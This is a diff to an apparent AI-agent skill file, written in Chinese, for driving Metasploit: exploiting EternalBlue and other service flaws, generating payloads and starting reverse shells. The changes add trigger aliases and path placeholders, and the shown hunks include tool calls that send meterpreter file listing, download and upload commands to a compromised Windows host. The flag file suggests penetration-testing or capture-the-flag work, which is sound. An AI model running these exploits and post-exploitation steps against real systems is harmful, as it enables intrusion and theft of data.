@@ -1,14 +1,15 @@
-<!-- archived from /root/.hermes/skills/security/msf-oneshot/SKILL.md on 2026-10-21 -->
-
 ---
 name: msf-oneshot
+aliases: ["用msf打永恒之蓝", "一行命令起反弹shell", "msf生成个payload", "msf连上去提权"]
 description: Metasploit Framework 调用方法论（一行式 + 交互式）。当需要利用操作系统级漏洞（如 EternalBlue/MS17-010）、数据库远程漏洞（如 PostgreSQL/MySQL RCE）、网络服务漏洞（SMB/RDP/FTP）、需要生成 payload、启动反弹 shell…
 metadata:
   tags: "metasploit,msf,msfconsole,meterpreter,exploit,eternalblue,ms17-010,payload,远程利用,操作系统漏洞,数据库漏洞,后渗透,msfvenom,handler,interactive_session"
   category: "tool"
 ---
 
-> 归档卡：原目录 `/root/.hermes/skills/security/msf-oneshot`。卡内 `references/…`、`scripts/…`、`templates/…` 均相对原目录；读取用 `read_file('/root/.hermes/skills/security/msf-oneshot/…')`，不要相对 `references/legacy/` 解析。
+<!-- archived from <DSH_HOME>/skills/security/msf-oneshot/SKILL.md on 2026-10-21 -->
+
+> 归档卡：原目录 `<DSH_HOME>/skills/security/msf-oneshot`。卡内 `references/…`、`scripts/…`、`templates/…` 均相对原目录；读取用 `read_file('<DSH_HOME>/skills/security/msf-oneshot/…')`，不要相对 `references/legacy/` 解析。
 
 # Metasploit Framework 调用方法论
 
@@ -231,7 +232,7 @@ interactive_session(action="send", session_name="msf_handler", command="ipconfig
 
 ```
 # 文件系统操作
-interactive_session(action="send", session_name="msf_handler", command="ls C:\\Users\\", wait=3)
+interactive_session(action="send", session_name="msf_handler", command="ls C:\Users\<USER>", wait=3)
 interactive_session(action="send", session_name="msf_handler", command="download C:\\flag.txt /tmp/flag.txt", wait=5)
 interactive_session(action="send", session_name="msf_handler", command="upload /tmp/tool.exe C:\\temp\\tool.exe", wait=5)
 
